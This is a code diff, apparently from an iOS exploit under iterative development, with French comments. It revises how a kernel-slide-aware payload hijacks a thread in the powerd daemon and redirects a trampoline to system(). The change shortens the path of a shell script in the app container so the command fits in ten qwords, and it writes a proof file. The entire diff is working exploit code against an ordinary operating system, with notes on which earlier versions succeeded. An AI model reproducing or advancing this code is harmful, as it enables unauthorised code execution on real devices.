@@ -1939,7 +1939,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v206 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v207 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v206): system(), et on ne touche plus un fil libere =====
+        // ===== S39 (v207): script a la racine du conteneur (10 qwords, budget ANE) =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2087,6 +2087,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         // reecrit l'AST dessus.  On lit donc le siglist AVANT de reposer
         // l'AST, on supprime le nettoyage (le fil n'existe plus), et le
         // trampoline redevient system pour executer enfin le script.
+        //
+        // v207 : v206 a arme incomplètement (ast=-4, lectures de siglist en
+        // echec) parce que la commande `sh <Documents>/x.sh` fait 94 octets,
+        // soit 12 qwords, alors que v205 — qui a livre — n'en ecrivait que 10.
+        // Le script passe donc a la racine du conteneur : `<conteneur>/x`,
+        // 74 octets, et la commande en fait 77, soit 10 qwords.  La preuve
+        // passe aussi a la racine : `<conteneur>/r`.
         {
             int (^wF2B)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
                 for (int i = 0; i < 6; i++) {
@@ -2118,9 +2125,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // ---------- 1) le script ----------
             NSString *docDir = NSSearchPathForDirectoriesInDomains(
                 NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-            NSString *scriptPath = [docDir
-                stringByAppendingPathComponent:@"x.sh"];
-            NSString *proofPath = [docDir stringByAppendingPathComponent:@"r"];
+            NSString *scriptPath =
+                [NSHomeDirectory() stringByAppendingPathComponent:@"x"];
+            // v207 : script a la racine du conteneur
+            NSString *proofPath =
+                [NSHomeDirectory() stringByAppendingPathComponent:@"r"];
             NSString *deliveredPath =
                 [NSHomeDirectory() stringByAppendingPathComponent:@"D"];
             if (inject) {
